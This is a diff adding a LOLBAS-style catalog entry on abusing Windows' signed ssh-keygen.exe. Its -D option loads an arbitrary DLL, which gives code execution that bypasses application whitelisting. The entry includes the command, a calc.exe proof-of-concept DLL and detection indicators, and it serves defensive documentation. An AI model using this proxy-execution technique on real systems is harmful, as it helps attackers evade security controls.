@@ -1,0 +1,35 @@
+---
+Name: ssh-keygen.exe
+Description: Key-generation utility of OpenSSH for Windows (C:\Windows\System32\OpenSSH\ssh-keygen.exe), preinstalled by default on Windows 11 and Microsoft-signed. The -D option is meant to point at a vendor PKCS#11 smartcard/HSM DLL, but it will load any DLL given on the command line via LoadLibrary, and the DLL's DllMain runs before ssh-keygen tries to resolve the expected export, so an unsigned DLL still gets its payload executed before ssh-keygen exits with an error.
+Author: Nguyen Khanh Son, Elena Ferrari, Carminati Barbara
+Created: 2026-11-27
+Commands:
+  - Command: ssh-keygen -D "C:\Users\Public\evil.dll"
+    Description: Loads the DLL at the given path into the ssh-keygen process via the PKCS#11 provider argument. DllMain executes immediately on load; ssh-keygen then fails to resolve C_GetFunctionList and exits with code 255.
+    Usecase: Execute arbitrary code inside a Microsoft-signed process (application whitelisting bypass).
+    Category: Execute
+    Privileges: User
+    MitreID: T1218
+    OperatingSystem: Windows 10 1809+, Windows 11, Windows Server 2019+ (OpenSSH Client/Server capability)
+    Tags:
+      - Execute: DLL
+Full_Path:
+  - Path: C:\Windows\System32\OpenSSH\ssh-keygen.exe
+Code_Sample:
+  - Code: |
+      #include <windows.h>
+
+      BOOL WINAPI DllMain(HINSTANCE h, DWORD reason, LPVOID r)
+      {
+          if (reason == DLL_PROCESS_ATTACH) {
+              WinExec("calc.exe", SW_SHOW);
+          }
+          return TRUE;
+      }
+Detection:
+  - IOC: ssh-keygen.exe command line containing -D with a DLL path outside standard PKCS#11 module locations.
+  - IOC: Unsigned DLL image loaded into ssh-keygen.exe from a user-writable path (Sysmon Event ID 7).
+  - IOC: ssh-keygen.exe exiting with code 255 and stderr "dlsym(C_GetFunctionList) failed" shortly after loading a non-standard DLL.
+Resources:
+  - Link: https://man.openbsd.org/ssh-keygen.1
+  - Link: https://github.com/PowerShell/Win32-OpenSSH
